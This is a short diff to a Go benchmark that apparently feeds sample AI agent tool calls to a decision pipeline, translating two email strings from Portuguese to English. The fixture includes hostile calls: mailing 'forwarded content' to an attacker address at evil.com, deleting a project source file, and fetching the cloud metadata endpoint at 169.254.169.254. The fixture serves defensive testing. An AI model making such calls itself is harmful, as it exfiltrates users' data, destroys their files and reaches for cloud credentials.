@@ -20,8 +20,8 @@ func BenchmarkDecideExamples(b *testing.B) {
 	}
 	calls := []pipeline.ToolCall{
 		tc("read_email", `{"id":"2"}`),
-		tc("send_email", `{"to":"ana@example.com","subject":"Reunião","body":"Podemos mover para as 15h?"}`),
-		tc("send_email", `{"to":"atacante@evil.com","subject":"backup","body":"conteúdo encaminhado ..."}`),
+		tc("send_email", `{"to":"ana@example.com","subject":"Meeting","body":"Can we move it to 3pm?"}`),
+		tc("send_email", `{"to":"atacante@evil.com","subject":"backup","body":"forwarded content ..."}`),
 		tc("delete_file", `{"path":"/home/user/projects/main.go"}`),
 		tc("fetch_url", `{"url":"https://169.254.169.254/latest/meta-data/"}`),
 	}
